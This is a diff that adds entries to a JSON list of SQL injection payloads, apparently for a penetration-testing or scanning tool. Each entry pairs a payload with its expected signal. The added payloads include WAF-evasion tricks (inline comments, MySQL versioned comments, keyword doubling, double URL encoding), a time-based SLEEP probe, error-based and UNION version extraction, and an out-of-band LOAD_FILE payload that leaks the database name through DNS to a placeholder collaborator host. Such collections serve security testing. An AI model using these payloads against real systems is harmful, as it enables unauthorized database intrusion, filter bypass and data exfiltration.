@@ -98,5 +98,85 @@
     "encoding": "none",
     "expected_signal": "false condition returns different result",
     "verify": "pair with 1 AND 1=1 to confirm differential"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "'/**/OR/**/1=1-- -",
+    "encoding": "none",
+    "expected_signal": "boolean true differential where space-separated OR is blocked; comment acts as whitespace",
+    "verify": "baseline vs payload; confirm with boolean false variant; comment-separator evasion"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "'/*!50000OR*/'1'='1'-- -",
+    "encoding": "none",
+    "expected_signal": "MySQL versioned comment executes OR on matching versions while naive filters see a comment",
+    "verify": "baseline vs payload; MySQL >= 5.0.0 conditional execution"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "' OORR '1'='1' -- -",
+    "encoding": "none",
+    "expected_signal": "single-pass keyword stripping reassembles OORR into OR",
+    "verify": "diagnostic for naive one-pass keyword removers; confirm boolean differential"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "%2527%2520OR%2520%25271%2527%253D%25271",
+    "encoding": "double-url",
+    "expected_signal": "diagnostic: double-decoding backend reassembles the boolean expression",
+    "verify": "compare single vs double encoded variants against baseline"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "time-based blind",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "'/**/OR/**/SLEEP(5)-- -",
+    "encoding": "none",
+    "expected_signal": "time delay where SLEEP keyword with spaces is blocked",
+    "verify": "timing differential >= delay on true branch only"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "postgres",
+    "waf": "none",
+    "payload": "' AND 1=CAST((SELECT version()) AS int)-- -",
+    "encoding": "none",
+    "expected_signal": "error message contains PostgreSQL version string",
+    "verify": "error-based extraction stop at first version leak"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "waf-evasion",
+    "waf": "generic",
+    "payload": "' UNION ALL SELECT NULL,@@version-- -",
+    "encoding": "none",
+    "expected_signal": "union output where plain UNION SELECT (with spaces) is blocked",
+    "verify": "union output diff vs baseline"
+  },
+  {
+    "bug_class": "sqli",
+    "context": "string parameter",
+    "tech": "oob",
+    "waf": "none",
+    "payload": "' OR LOAD_FILE(CONCAT(CHAR(92),CHAR(92),DATABASE(),'.oob.example.invalid/',CHAR(120)))-- -",
+    "encoding": "none",
+    "expected_signal": "DNS lookup at collaborator host encoding the database name",
+    "verify": "replace oob.example.invalid with your collaborator; confirm lookup; low volume; needs FILE privilege"
   }
 ]
